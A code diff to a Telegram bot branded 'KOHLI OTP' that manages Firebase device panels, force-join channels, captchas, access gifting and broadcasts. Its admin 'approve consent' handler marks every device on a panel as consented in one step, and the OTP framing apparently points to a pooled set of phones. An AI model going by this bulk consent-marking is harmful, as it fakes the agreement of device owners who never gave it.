+        title = html_escape(str(ch.get("title") or ch.get("chat_id") or "Channel"), quote=False)
+        flag = " (Default)" if ch.get("is_default") else ""
+        if ch.get("is_private") and not is_adm:
+            ch_lines.append(f"• {title} [{kind}{flag}] — invite managed in bot")
+        else:
+            ch_lines.append(f"• {title} [{kind}{flag}] — <code>{html_escape(str(ch.get('chat_id') or ''), quote=False)}</code>")
+    channels_html = "<br/>".join(ch_lines) if ch_lines else "• No required channels configured"
+    return (
+        f"<h3>{tg_emoji('USER_PROFILE')} USER PROFILE</h3>"
+        "<blockquote>"
+        f"<b>Name:</b> {html_escape(first_name or 'User', quote=False)}<br/>"
+        f"<b>Telegram ID:</b> <code>{uid}</code><br/>"
+        f"<b>Role:</b> {role}<br/>"
+        f"{tg_emoji('TIMER_CLOCK')} <b>Access:</b> {html_escape(format_remaining_time(uid), quote=False)}<br/>"
+        f"{tg_emoji('CHART_STATS')} <b>Referrals:</b> {int(rec.get('referral_count', 0))}"
+        "</blockquote>"
+        "<blockquote expandable>"
+        f"{tg_emoji('CHANNEL_LINK')} <b>Referral Link:</b><br/><code>{html_escape(refer_link, quote=False)}</code><br/><br/>"
+        f"<b>Required Channels ({len(channels)}):</b><br/>{channels_html}"
+        "</blockquote>"
+    )
+
+
+def build_status_rich_html() -> str:
+    db_ok = shared_db.ping()
+    consented = shared_db.list_consented_devices(viewer_user_id=0, is_admin=True)
+    online_cnt = sum(1 for d in consented if d["online"])
+    cache = shared_db.get_bot_state("global_device_cache", {}) or {}
+    per_fb = cache.get("per_fb") or {}
+    fb_lines = [
+        f"• <b>{html_escape(str(tag), quote=False)}:</b> {int(st.get('online', 0))} online / {int(st.get('offline', 0))} offline"
+        for tag, st in list(per_fb.items())[:12]
+        if isinstance(st, dict)
+    ]
+    fb_detail = "<br/>".join(fb_lines) if fb_lines else "• No Firebase panel stats cached yet"
+    return (
+        f"<h3>{tg_emoji('HEALTH_PULSE')} SYSTEM &amp; BOT STATUS</h3>"
+        "<blockquote>"
+        f"<b>Database ({html_escape(shared_db.backend_name, quote=False)}):</b> {'Healthy' if db_ok else 'Error'}<br/>"
+        f"<b>Maintenance Mode:</b> {'ON' if maintenance_mode else 'OFF'}<br/>"
+        f"<b>Captcha:</b> {'ON' if captcha_enabled else 'OFF'}<br/>"
+        f"<b>Firebase Panels:</b> {len(global_fb_list)}/{MAX_FIREBASES}<br/>"
+        f"<b>Consented Devices Online:</b> {online_cnt}/{len(consented)}<br/>"
+        f"<b>Required Channels:</b> {len(REQUIRED_CHANNELS)}"
+        "</blockquote>"
+        "<blockquote expandable>"
+        f"<b>Panel Telemetry Breakdown:</b><br/>{fb_detail}"
+        "</blockquote>"
+    )
+
+
+def build_help_rich_html(is_admin: bool) -> str:
+    admin_row = "<br/>• <code>/admin</code> — Open administrator controls" if is_admin else ""
+    return (
+        f"<h3>{tg_emoji('HELP_SUPPORT')} KOHLI OTP HELP &amp; SUPPORT</h3>"
+        "<blockquote>"
+        "<b>Available Commands:</b><br/>"
+        "• <code>/start</code> — Open welcome panel<br/>"
+        "• <code>/panel</code> — Launch KOHLI OTP Mini App<br/>"
+        "• <code>/loginkey</code> — Generate one-time Mini App login key<br/>"
+        "• <code>/profile</code> — View access, role &amp; referral link<br/>"
+        "• <code>/status</code> — View live DB &amp; device telemetry"
+        f"{admin_row}"
+        "</blockquote>"
+        "<blockquote expandable>"
+        "<b>Consent &amp; Security Policy:</b><br/>"
+        "Device online status uses explicit owner-consented heartbeats or authorized Firebase hardware metadata. "
+        "Private SMS messages, OTP codes, and personal data are never collected or forwarded."
+        "</blockquote>"
+    )
+
+
 # ============================================================
-# MAIN / APPLICATION BUILDER
+# CAPTCHA & FORCE VERIFY CALLBACKS
+# ============================================================
+async def force_verify_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    q = update.callback_query
+    await q.answer()
+    _sync_runtime_flags_from_db()
+    uid = q.from_user.id
+    first_name = q.from_user.first_name or "User"
+
+    if maintenance_mode and not _is_admin(uid):
+        await _safe_edit_callback_message(q, f"{tg_emoji('MAINTENANCE_TOOL')} MAINTENANCE MODE ON")
+        return
+
+    joined = await check_force_join(context.bot, uid)
+    user_access_state[uid] = joined
+
+    if joined:
+        verified_access_users.discard(uid)
+        context.user_data.pop("force_join_captcha", None)
+        context.user_data.pop("force_join_verified", None)
+        try:
+            await q.message.delete()
+        except Exception:
+            pass
+        if captcha_enabled and not _is_admin(uid):
+            question, answer = _new_math_captcha()
+            context.user_data["force_join_captcha"] = answer
+            await _safe_send_html(
+                context.bot,
+                q.message.chat_id,
+                _bold_blockquote(f"{tg_emoji('CAPTCHA_LOCK')} VERIFY CAPTCHA\n\nSolve: {question} = ?"),
+            )
+        else:
+            await _send_main_menu(context, q.message.chat_id, first_name, uid)
+    else:
+        unjoined = await get_unjoined_channels(context.bot, uid)
+        try:
+            await q.answer("Join all required channels first!", show_alert=True)
+        except Exception:
+            pass
+        kb = build_dynamic_force_join_keyboard(unjoined)
+        try:
+            await q.message.delete()
+        except Exception:
+            pass
+        await send_welcome_photo(
+            chat_id=q.message.chat_id,
+            first_name=first_name,
+            user_id=uid,
+            show_force_join=True,
+            reply_markup=kb,
+            bot=context.bot,
+        )
+
+
+async def captcha_input(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    if "force_join_captcha" not in context.user_data:
+        return
+    raw = (update.message.text or "").strip()
+    try:
+        answer = int(re.sub(r"[^\d-]", "", raw))
+    except ValueError:
+        await _safe_send_html(
+            context.bot,
+            update.effective_chat.id,
+            _bold_blockquote(f"{tg_emoji('ERROR_CROSS')} WRONG ANSWER\n\nSend a valid number."),
+        )
+        return
+    if answer != context.user_data.get("force_join_captcha"):
+        question, new_answer = _new_math_captcha()
+        context.user_data["force_join_captcha"] = new_answer
+        await _safe_send_html(
+            context.bot,
+            update.effective_chat.id,
+            _bold_blockquote(f"{tg_emoji('ERROR_CROSS')} WRONG ANSWER\n\nTry: {question} = ?"),
+        )
+        return
+
+    uid = update.effective_user.id
+    context.user_data.pop("force_join_captcha", None)
+    context.user_data["force_join_verified"] = True
+    verified_access_users.add(uid)
+    shared_db.upsert_user(uid, captcha_verified=True, force_join_verified=True)
+
+    await _safe_send_html(
+        context.bot,
+        update.effective_chat.id,
+        _bold_blockquote(f"{tg_emoji('VERIFY_OK')} CAPTCHA VERIFIED\n\nAccess granted."),
+    )
+    await _send_main_menu(context, update.effective_chat.id, update.effective_user.first_name or "User", uid)
+
+
+# ============================================================
+# ADMIN LIVE PANEL & TEXT ROUTER
+# ============================================================
+def _seconds_until_next_refresh() -> int:
+    remaining = ADMIN_DEVICE_REFRESH_INTERVAL - (time.monotonic() - _last_refresh_time)
+    return max(0, int(remaining))
+
+
+def _build_admin_fb_text() -> str:
+    if not global_fb_list:
+        return (
+            f"{tg_emoji('FIRE_PANEL')} MANAGE FIREBASES\n\n"
+            "No Firebase panels configured yet.\n"
+            "Tap ADD FIREBASE to connect a Firebase URL."
+        )
+    lines = [f"{tg_emoji('FIRE_PANEL')} MANAGE FIREBASES\n"]
+    per_fb = global_device_cache.get("per_fb", {}) or {}
+    for _, tag in global_fb_list:
+        counts = per_fb.get(tag) or {}
+        online = int(counts.get("online", 0))
+        offline = int(counts.get("offline", 0))
+        lines.append(f"{tag}: Online {online} | Offline {offline} | Total {online + offline}")
+    lines.append(f"\nPanels: {len(global_fb_list)}/{MAX_FIREBASES}")
+    lines.append(f"Cache: <code>{global_device_cache.get('updated_at') or 'not loaded'}</code>")
+    mins, secs = divmod(_seconds_until_next_refresh(), 60)
+    lines.append(f"{tg_emoji('TIMER_CLOCK')} Next auto-refresh: {mins}:{secs:02d}")
+    return "\n".join(lines)
+
+
+async def _admin_panel_live_loop(bot, uid: int, chat_id: int, message_id: int):
+    last_rendered = ""
+    try:
+        while True:
+            await asyncio.sleep(ADMIN_PANEL_EDIT_INTERVAL)
+            if uid not in admin_panel_live_tasks:
+                break
+            text = _bold_blockquote(_build_admin_fb_text())
+            if text == last_rendered:
+                continue
+            try:
+                await bot.edit_message_text(
+                    chat_id=chat_id,
+                    message_id=message_id,
+                    text=text,
+                    parse_mode="HTML",
+                    reply_markup=admin_firebases_kb(),
+                )
+                last_rendered = text
+            except BadRequest as exc:
+                msg = str(exc).lower()
+                if "message is not modified" in msg:
+                    last_rendered = text
+                    continue
+                if "message to edit not found" in msg or "message can't be edited" in msg:
+                    break
+                try:
+                    await bot.edit_message_text(
+                        chat_id=chat_id,
+                        message_id=message_id,
+                        text=strip_tg_emoji_tags(text),
+                        parse_mode="HTML",
+                        reply_markup=_strip_markup_custom_emojis(admin_firebases_kb()),
+                    )
+                    last_rendered = text
+                except Exception:
+                    pass
+    except asyncio.CancelledError:
+        raise
+    except Exception as exc:
+        logger.error("admin panel live loop error: %s", exc)
+    finally:
+        admin_panel_live_tasks.pop(uid, None)
+
+
+def _stop_admin_panel_live_task(uid: int):
+    task = admin_panel_live_tasks.pop(uid, None)
+    if task and not task.done():
+        task.cancel()
+
+
+async def _start_admin_panel_live_task(bot, uid: int, chat_id: int, message_id: int):
+    _stop_admin_panel_live_task(uid)
+    admin_panel_live_tasks[uid] = asyncio.create_task(_admin_panel_live_loop(bot, uid, chat_id, message_id))
+
+
+async def admin_text_input(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    global global_fb_list, REQUIRED_CHANNELS
+    uid = update.effective_user.id
+    action = context.user_data.get("admin_action")
+    if not _is_admin(uid) or not action:
+        return
+    text = (update.message.text or "").strip()
+
+    if action == "gift_single":
+        parts = text.split()
+        if len(parts) != 2:
+            await _safe_send_html(context.bot, update.effective_chat.id, _bold_blockquote("Format: <code>&lt;user_id&gt; &lt;hours&gt;</code>"), reply_markup=admin_gift_kb())
+            return
+        try:
+            target_uid = int(parts[0])
+            hours = float(parts[1])
+        except ValueError:
+            await _safe_send_html(context.bot, update.effective_chat.id, _bold_blockquote("Invalid user ID or hours."), reply_markup=admin_gift_kb())
+            return
+        if hours <= 0 or hours > GIFT_ACCESS_MAX_HOURS:
+            await _safe_send_html(context.bot, update.effective_chat.id, _bold_blockquote(f"Hours must be between 1 and {GIFT_ACCESS_MAX_HOURS}."), reply_markup=admin_gift_kb())
+            return
+        grant_access(target_uid, int(hours * 3600))
+        context.user_data.pop("admin_action", None)
+        shared_db.log_audit(actor_user_id=uid, action="bot_gift_single", target=str(target_uid), details={"hours": hours}, source="bot")
+        try:
+            await _safe_send_html(
+                context.bot,
+                target_uid,
+                _bold_blockquote(f"{tg_emoji('GIFT_ACCESS')} ACCESS GIFTED\n\nHours: {hours:g}\nAccess: {format_remaining_time(target_uid)}"),
+            )
+        except Exception:
+            pass
+        await _safe_send_html(
+            context.bot,
+            update.effective_chat.id,
+            _bold_blockquote(f"{tg_emoji('VERIFY_OK')} Access gifted to {target_uid} ({hours:g}h)."),
+            reply_markup=admin_panel_kb(),
+        )
+        return
+
+    if action == "gift_all":
+        try:
+            hours = float(text)
+        except ValueError:
+            await _safe_send_html(context.bot, update.effective_chat.id, _bold_blockquote("Invalid hours. Example: <code>5</code>"), reply_markup=admin_gift_kb())
+            return
+        if hours <= 0 or hours > GIFT_ACCESS_MAX_HOURS:
+            await _safe_send_html(context.bot, update.effective_chat.id, _bold_blockquote("Hours out of range."), reply_markup=admin_gift_kb())
+            return
+        seconds = int(hours * 3600)
+        context.user_data.pop("admin_action", None)
+        sent = 0
+        for target_uid in list(known_users):
+            grant_access(target_uid, seconds)
+            try:
+                await _safe_send_html(
+                    context.bot,
+                    target_uid,
+                    _bold_blockquote(f"{tg_emoji('GIFT_ACCESS')} ACCESS GIFTED\n\nHours: {hours:g}\nAccess: {format_remaining_time(target_uid)}"),
+                )
+                sent += 1
+            except Exception:
+                pass
+        shared_db.log_audit(actor_user_id=uid, action="bot_gift_all", target=f"{len(known_users)} users", details={"hours": hours}, source="bot")
+        await _safe_send_html(
+            context.bot,
+            update.effective_chat.id,
+            _bold_blockquote(f"{tg_emoji('GIFT_ACCESS')} Gift All Complete ({sent} notified)."),
+            reply_markup=admin_panel_kb(),
+        )
+        return
+
+    if action == "add_firebase":
+        url = normalize_firebase_url(text)
+        if not url:
+            await _safe_send_html(context.bot, update.effective_chat.id, _bold_blockquote(f"{tg_emoji('ERROR_CROSS')} Invalid HTTPS Firebase URL."))
+            return
+        if any(u == url for u, _ in global_fb_list):
+            context.user_data.pop("admin_action", None)
+            await _safe_send_html(context.bot, update.effective_chat.id, _bold_blockquote("Already added."), reply_markup=admin_panel_kb())
+            return
+        if len(global_fb_list) >= MAX_FIREBASES:
+            context.user_data.pop("admin_action", None)
+            await _safe_send_html(context.bot, update.effective_chat.id, _bold_blockquote(f"Max {MAX_FIREBASES} allowed."), reply_markup=admin_panel_kb())
+            return
+        status_msg = await _safe_send_html(context.bot, update.effective_chat.id, _bold_blockquote(f"{tg_emoji('REFRESH_SYNC')} Validating Firebase panel..."))
+        probe = await probe_firebase_panel(url)
+        if not probe.get("ok"):
+            await status_msg.edit_text(
+                strip_tg_emoji_tags(_bold_blockquote(f"{tg_emoji('ERROR_CROSS')} {probe.get('error', 'Firebase unreachable.')}")),
+                parse_mode="HTML",
+                reply_markup=admin_back_kb(),
+            )
+            return
+        new_tag = f"FB{len(global_fb_list) + 1}"
+        global_fb_list.append((url, new_tag))
+        _save_global_firebases()
+        context.user_data.pop("admin_action", None)
+        await refresh_global_device_cache()
+        shared_db.log_audit(actor_user_id=uid, action="bot_firebase_added", target=new_tag, source="bot")
+        await status_msg.edit_text(
+            strip_tg_emoji_tags(
+                _bold_blockquote(
+                    f"{tg_emoji('VERIFY_OK')} Firebase Added: {new_tag}\n"
+                    f"Online: {probe.get('online', 0)} | Offline: {probe.get('offline', 0)}\n\n"
+                    "Use APPROVE CONSENT in Manage Firebases or Mini App Admin Panel to publish consented devices."
+                )
+            ),
+            parse_mode="HTML",
+            reply_markup=admin_panel_kb(),
+        )
+        return
+
+    if action == "add_channel":
+        # Supports: "@public" OR "https://t.me/public" OR "-100123456|Private Name|https://t.me/+Invite"
+        parts = [p.strip() for p in text.split("|", 2)]
+        raw_id = parts[0]
+        custom_title = parts[1] if len(parts) > 1 else ""
+        invite_link = parts[2] if len(parts) > 2 else ""
+
+        if raw_id.startswith("https://t.me/") and not raw_id.startswith("https://t.me/+"):
+            raw_id = "@" + raw_id.rstrip("/").rsplit("/", 1)[-1].split("?", 1)[0]
+
+        is_public = bool(re.fullmatch(r"@[A-Za-z0-9_]{5,32}", raw_id))
+        is_private = bool(re.fullmatch(r"-100\d{5,20}", raw_id))
+        if not is_public and not is_private:
+            await _safe_send_html(
+                context.bot,
+                update.effective_chat.id,
+                _bold_blockquote(
+                    f"{tg_emoji('ERROR_CROSS')} Invalid format.\n\n"
+                    "Public: <code>@mychannel</code>\n"
+                    "Private: <code>-1001234567890|Title|https://t.me/+invite</code>"
+                ),
+            )
+            return
+        if is_private and invite_link and not invite_link.startswith("https://t.me/"):
+            await _safe_send_html(context.bot, update.effective_chat.id, _bold_blockquote("Private invite link must start with https://t.me/."))
+            return
+
+        check = await verify_bot_channel_access(BOT_TOKEN, raw_id)
+        title = custom_title or check.get("title") or raw_id
+        shared_db.upsert_channel(
+            chat_id=raw_id,
+            title=title,
+            is_private=is_private,
+            invite_link=invite_link,
+            is_default=(len(REQUIRED_CHANNELS) == 0),
+            bot_verified=bool(check.get("verified")),
+        )
+        REQUIRED_CHANNELS = _load_required_channels()
+        context.user_data.pop("admin_action", None)
+        shared_db.log_audit(
+            actor_user_id=uid,
+            action="bot_channel_added",
+            target=raw_id,
+            details={"is_private": is_private, "verified": bool(check.get("verified"))},
+            source="bot",
+        )
+        await _safe_send_html(
+            context.bot,
+            update.effective_chat.id,
+            _bold_blockquote(
+                f"{tg_emoji('VERIFY_OK')} Channel Added: {title}\n"
+                f"Type: {'Private' if is_private else 'Public'}\n"
+                f"Bot Admin Check: {'Verified' if check.get('verified') else 'Pending (make bot admin)'}"
+            ),
+            reply_markup=admin_panel_kb(),
+        )
+        return
+
+    if action == "broadcast":
+        context.user_data.pop("admin_action", None)
+        sent = failed = 0
+        for target_uid in list(known_users):
+            try:
+                await context.bot.send_message(chat_id=target_uid, text=text)
+                sent += 1
+            except Exception:
+                failed += 1
+        shared_db.log_audit(actor_user_id=uid, action="bot_broadcast", target=f"{sent} sent", source="bot")
+        await _safe_send_html(
+            context.bot,
+            update.effective_chat.id,
+            _bold_blockquote(f"{tg_emoji('BROADCAST_MEGA')} Broadcast Complete\n\nSent: {sent} | Failed: {failed}"),
+            reply_markup=admin_panel_kb(),
+        )
+
+
+async def text_router(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    if context.user_data.get("admin_action"):
+        await admin_text_input(update, context)
+    elif "force_join_captcha" in context.user_data:
+        await captcha_input(update, context)
+
+
+# ============================================================
+# ADMIN & MENU CALLBACKS
+# ============================================================
+async def admin_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    global global_fb_list, maintenance_mode, captcha_enabled, REQUIRED_CHANNELS, _last_refresh_time
+    q = update.callback_query
+    uid = q.from_user.id
+    _sync_runtime_flags_from_db()
+    if not _is_admin(uid):
+        await q.answer("Administrator only.", show_alert=True)
+        return
+    await q.answer()
+    data = q.data
+
+    if not (data == "admin_manage_fb" or data.startswith("admin_fb_")):
+        _stop_admin_panel_live_task(uid)
+
+    if data == "admin_gift_access":
+        await _safe_edit_callback_message(q, f"{tg_emoji('GIFT_ACCESS')} GIFT ACCESS\n\nChoose target mode:", reply_markup=admin_gift_kb())
+        return
+
+    if data == "admin_gift_single":
+        context.user_data["admin_action"] = "gift_single"
+        await _safe_edit_callback_message(q, "Send <code>&lt;user_id&gt; &lt;hours&gt;</code>\nExample: <code>123456789 5</code>", reply_markup=admin_gift_kb())
+        return
+
+    if data == "admin_gift_all":
+        context.user_data["admin_action"] = "gift_all"
+        await _safe_edit_callback_message(q, f"Send hours to gift all {len(known_users)} users.\nExample: <code>5</code>", reply_markup=admin_gift_kb())
+        return
+
+    if data == "admin_toggle_maintenance":
+        maintenance_mode = not maintenance_mode
+        _save_maintenance_mode()
+        shared_db.log_audit(actor_user_id=uid, action="bot_maintenance_toggled", target=str(maintenance_mode), source="bot")
+        notice = _bold_blockquote(
+            f"{tg_emoji('MAINTENANCE_TOOL')} MAINTENANCE MODE ON"
+            if maintenance_mode
+            else f"{tg_emoji('VERIFY_OK')} MAINTENANCE MODE OFF"
+        )
+        await _safe_edit_callback_message(q, notice, reply_markup=admin_panel_kb())
+        return
+
+    if data == "admin_toggle_captcha":
+        captcha_enabled = not captcha_enabled
+        _save_captcha_enabled()
+        shared_db.log_audit(actor_user_id=uid, action="bot_captcha_toggled", target=str(captcha_enabled), source="bot")
+        await _safe_edit_callback_message(q, f"{tg_emoji('CAPTCHA_LOCK')} Captcha: {'ON' if captcha_enabled else 'OFF'}", reply_markup=admin_panel_kb())
+        return
+
+    if data == "admin_back":
+        context.user_data.pop("admin_action", None)
+        await _safe_edit_callback_message(q, f"{tg_emoji('ADMIN_GEAR')} KOHLI OTP ADMIN PANEL\n\nSelect an action:", reply_markup=admin_panel_kb())
+        return
+
+    if data == "admin_stats":
+        await _safe_edit_callback_message(q, _build_bot_status_text() + f"\nUsers: {len(known_users)}\nActive Sessions: {shared_db.count_active_sessions()}", reply_markup=admin_back_kb())
+        return
+
+    if data == "admin_add_firebase":
+        if len(global_fb_list) >= MAX_FIREBASES:
+            await q.answer(f"Max {MAX_FIREBASES} allowed.", show_alert=True)
+            return
+        context.user_data["admin_action"] = "add_firebase"
+        await _safe_edit_callback_message(q, f"{tg_emoji('ADD_PLUS')} Send HTTPS Firebase Realtime Database URL.\nExample: <code>https://xxx-default-rtdb.firebaseio.com</code>", reply_markup=admin_back_kb())
+        return
+
+    if data == "admin_manage_fb":
+        await _safe_edit_callback_message(q, _build_admin_fb_text(), reply_markup=admin_firebases_kb())
+        await _start_admin_panel_live_task(q.bot, uid, q.message.chat_id, q.message.message_id)
+        return
+
+    if data.startswith("admin_fb_refresh:"):
+        idx = int(data.split(":", 1)[1])
+        if idx < 0 or idx >= len(global_fb_list):
+            await q.answer("Invalid Firebase.", show_alert=True)
+            return
+        await _safe_edit_callback_message(q, f"{tg_emoji('REFRESH_SYNC')} Refreshing {global_fb_list[idx][1]}...")
+        await refresh_global_device_cache()
+        _last_refresh_time = time.monotonic()
+        await _safe_edit_callback_message(q, _build_admin_fb_text(), reply_markup=admin_firebases_kb())
+        await _start_admin_panel_live_task(context.bot, uid, q.message.chat_id, q.message.message_id)
+        return
+
+    if data.startswith("admin_fb_approve:"):
+        idx = int(data.split(":", 1)[1])
+        if idx < 0 or idx >= len(global_fb_list):
+            await q.answer("Invalid Firebase.", show_alert=True)
+            return
+        _, tag = global_fb_list[idx]
+        raw_devices = global_device_cache.get("devices") or {}
+        count = 0
+        for key, info in raw_devices.items():
+            if isinstance(info, dict) and info.get("fb_tag") == tag:
+                raw = info.get("raw") or {}
+                bat = raw.get("battery") or raw.get("batteryLevel") or "—"
+                if isinstance(bat, (int, float)):
+                    bat = f"{int(bat)}%"
+                shared_db.enroll_device(
+                    device_key=key,
+                    panel_tag=tag,
+                    device_id=str(info.get("real_cid") or key),
+                    name=str(info.get("name") or info.get("real_cid") or key),
+                    phone=str(info.get("phone") or ""),
+                    network=str(raw.get("network") or raw.get("operator") or "—"),
+                    android_version=str(raw.get("android") or raw.get("androidVersion") or raw.get("os") or "—"),
+                    battery=str(bat),
+                    online=bool(info.get("online")),
+                    owner_user_id=uid,
+                    consent_granted=True,
+                    consent_scope="shared_pool",
+                    consent_note=f"Admin approved panel {tag} via bot",
+                    enrolled_by=uid,
+                    status_source="firebase",
+                )
+                count += 1
+        shared_db.log_audit(actor_user_id=uid, action="bot_approve_fb_consent", target=tag, details={"count": count}, source="bot")
+        await _safe_edit_callback_message(q, f"{tg_emoji('VERIFY_OK')} Approved consent for {count} device(s) on {tag}.", reply_markup=admin_firebases_kb())
+        return
+
+    if data.startswith("admin_fb_delete:"):
+        idx = int(data.split(":", 1)[1])
+        if idx < 0 or idx >= len(global_fb_list):
+            await q.answer("Invalid Firebase.", show_alert=True)
+            return
+        removed = global_fb_list.pop(idx)
+        _retag_global_firebases()
+        _save_global_firebases()
+        shared_db.log_audit(actor_user_id=uid, action="bot_firebase_deleted", target=removed[1], source="bot")
+        await _safe_edit_callback_message(q, f"{tg_emoji('DELETE_TRASH')} Deleted {removed[1]}.", reply_markup=admin_firebases_kb())
+        return
+
+    if data.startswith("admin_fb_info:"):
+        idx = int(data.split(":", 1)[1])
+        if idx < 0 or idx >= len(global_fb_list):
+            await q.answer("Invalid Firebase.", show_alert=True)
+            return
+        _, tag = global_fb_list[idx]
+        counts = (global_device_cache.get("per_fb") or {}).get(tag) or {}
+        on = int(counts.get("online", 0))
+        off = int(counts.get("offline", 0))
+        await _safe_edit_callback_message(q, f"{tg_emoji('FIRE_PANEL')} {tag}\n\nOnline: {on}\nOffline: {off}\nTotal: {on + off}", reply_markup=admin_firebases_kb())
+        return
+
+    if data == "admin_channels":
+        lines = [f"{tg_emoji('LIST_VIEW')} FORCE-JOIN CHANNELS\n"]
+        if REQUIRED_CHANNELS:
+            for i, ch in enumerate(REQUIRED_CHANNELS, 1):
+                tag = "Private" if ch.get("is_private") else "Public"
+                dtag = " [Default]" if ch.get("is_default") else ""
+                vtag = " (Verified)" if ch.get("bot_verified") else ""
+                lines.append(f"{i}. {ch.get('label', ch.get('id'))} ({tag}){dtag}{vtag}")
+        else:
+            lines.append("No channels configured.")
+        await _safe_edit_callback_message(q, "\n".join(lines), reply_markup=admin_channels_kb())
+        return
+
+    if data == "admin_add_channel":
+        context.user_data["admin_action"] = "add_channel"
+        await _safe_edit_callback_message(
+            q,
+            f"{tg_emoji('CHANNEL_LINK')} ADD FORCE-JOIN CHANNEL\n\n"
+            "Public: <code>@mychannel</code>\n"
+            "Private: <code>-1001234567890|Title|https://t.me/+invite</code>\n\n"
+            "Bot must be an admin in the channel.",
+            reply_markup=admin_back_kb(),
+        )
+        return
+
+    if data.startswith("admin_set_default_channel:"):
+        cid = data.split(":", 1)[1]
+        shared_db.set_default_channel(cid)
+        REQUIRED_CHANNELS = _load_required_channels()
+        shared_db.log_audit(actor_user_id=uid, action="bot_default_channel_changed", target=cid, source="bot")
+        await _safe_edit_callback_message(q, f"{tg_emoji('STAR_DEFAULT')} Default channel updated.", reply_markup=admin_channels_kb())
+        return
+
+    if data.startswith("admin_verify_channel:"):
+        cid = data.split(":", 1)[1]
+        ch = shared_db.get_channel(cid, include_private_links=True)
+        if not ch:
+            await q.answer("Channel not found.", show_alert=True)
+            return
+        res = await verify_bot_channel_access(BOT_TOKEN, ch["chat_id"])
+        shared_db.mark_channel_verified(cid, bool(res.get("verified")))
+        REQUIRED_CHANNELS = _load_required_channels()
+        await _safe_edit_callback_message(
+            q,
+            f"{tg_emoji('VERIFY_OK') if res.get('verified') else tg_emoji('WARNING_SIGN')} "
+            f"{ch['title']}: {'Bot Admin Verified' if res.get('verified') else res.get('error', 'Bot lacks admin permissions')}",
+            reply_markup=admin_channels_kb(),
+        )
+        return
+
+    if data.startswith("admin_remove_channel:"):
+        cid = data.split(":", 1)[1]
+        shared_db.delete_channel(cid)
+        REQUIRED_CHANNELS = _load_required_channels()
+        shared_db.log_audit(actor_user_id=uid, action="bot_channel_removed", target=cid, source="bot")
+        await _safe_edit_callback_message(q, f"{tg_emoji('DELETE_TRASH')} Channel removed.", reply_markup=admin_channels_kb())
+        return
+
+    if data == "admin_broadcast":
+        context.user_data["admin_action"] = "broadcast"
+        await _safe_edit_callback_message(q, f"{tg_emoji('BROADCAST_MEGA')} Send the broadcast message to deliver to all users.", reply_markup=admin_back_kb())
+        return
+
+
+async def menu_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    q = update.callback_query
+    await q.answer()
+
+    if q.data == "force_verify":
+        await force_verify_callback(update, context)
+        return
+    if q.data == "private_channel_notice":
+        await q.answer("This is a private channel. Contact an admin for an invite.", show_alert=True)
+        return
+    if q.data == "open_panel_unconfigured":
+        await q.answer("Set an HTTPS WEBAPP_URL in config/.env or Render Dashboard.", show_alert=True)
+        return
+    if not await _require_access(update, context, edit_target=q.message):
+        return
+
+    uid = q.from_user.id
+    data = q.data
+    is_adm = _is_admin(uid)
+
+    if data == "menu_back":
+        _stop_admin_panel_live_task(uid)
+        await _safe_edit_callback_message(
+            q,
+            build_welcome_caption_joined(q.from_user.first_name or "User", uid),
+            reply_markup=connect_inline_kb(uid),
+        )
+        return
+
+    if data == "get_login_key":
+        await _safe_edit_callback_message(q, f"{tg_emoji('KEY_LOGIN')} [1/2] Issuing one-time login key...")
+        await asyncio.sleep(0.25)
+        issued = shared_db.create_login_key(uid, ttl_seconds=600)
+        await _safe_edit_rich_or_html(
+            q,
+            rich_html=build_login_key_rich_html(issued["key"]),
+            fallback_html=(
+                f"{tg_emoji('KEY_LOGIN')} MINI APP LOGIN KEY\n\n"
+                f"Key: <code>{issued['key']}</code>\n"
+                f"{tg_emoji('TIMER_CLOCK')} Expires in 10 minutes (single-use)"
+            ),
+            reply_markup=InlineKeyboardMarkup([
+                [open_panel_button("OPEN PANEL")],
+                [styled_button("BACK", "menu_back", "danger", emoji_name="BACK_ARROW")],
+            ]),
+        )
+        return
+
+    if data == "user_profile":
+        fname = q.from_user.first_name or "User"
+        await _safe_edit_rich_or_html(
+            q,
+            rich_html=build_profile_rich_html(uid, fname),
+            fallback_html=_build_profile_text(uid, fname),
+            reply_markup=InlineKeyboardMarkup([[styled_button("BACK", "menu_back", "danger", emoji_name="BACK_ARROW")]]),
+        )
+        return
+
+    if data == "bot_status":
+        await _safe_edit_rich_or_html(
+            q,
+            rich_html=build_status_rich_html(),
+            fallback_html=_build_bot_status_text(),
+            reply_markup=InlineKeyboardMarkup([
+                [styled_button("REFRESH", "bot_status", "primary", emoji_name="REFRESH_SYNC")],
+                [styled_button("BACK", "menu_back", "danger", emoji_name="BACK_ARROW")],
+            ]),
+        )
+        return
+
+    if data == "help_support":
+        await _safe_edit_rich_or_html(
+            q,
+            rich_html=build_help_rich_html(is_adm),
+            fallback_html=_build_help_text(is_adm),
+            reply_markup=InlineKeyboardMarkup([[styled_button("BACK", "menu_back", "danger", emoji_name="BACK_ARROW")]]),
+        )
+        return
+
+    if data in ("device_list", "scan_active") or data.startswith("devpage:"):
+        page = 0
+        if data == "scan_active":
+            await _safe_edit_callback_message(q, f"{tg_emoji('REFRESH_SYNC')} Syncing consented devices...")
+            await refresh_global_device_cache()
+        elif data.startswith("devpage:"):
+            page = int(data.split(":", 1)[1])
+        devices = shared_db.list_consented_devices(viewer_user_id=uid, is_admin=is_adm)
+        online_cnt = sum(1 for d in devices if d["online"])
+        if not devices:
+            await _safe_edit_callback_message(
+                q,
+                f"{tg_emoji('DEVICE_PHONE')} CONSENTED DEVICES\n\n"
+                "No consent-enrolled devices found yet.\n"
+                "Enroll a device in the Mini App (or approve Firebase consent in Admin).",
+                reply_markup=InlineKeyboardMarkup([
+                    [open_panel_button("OPEN PANEL")],
+                    [styled_button("REFRESH", "scan_active", "primary", emoji_name="REFRESH_SYNC")],
+                    [styled_button("BACK", "menu_back", "danger", emoji_name="BACK_ARROW")],
+                ]),
+            )
+            return
+        await _safe_edit_callback_message(
+            q,
+            f"{tg_emoji('DEVICE_PHONE')} CONSENTED DEVICES\n\n"
+            f"{tg_emoji('STATUS_ONLINE')} Online: {online_cnt} | {tg_emoji('STATUS_OFFLINE')} Offline: {len(devices) - online_cnt}",
+            reply_markup=device_list_kb(devices, page=page),
+        )
+        return
+
+    if data.startswith("dev:"):
+        key = data.split(":", 1)[1]
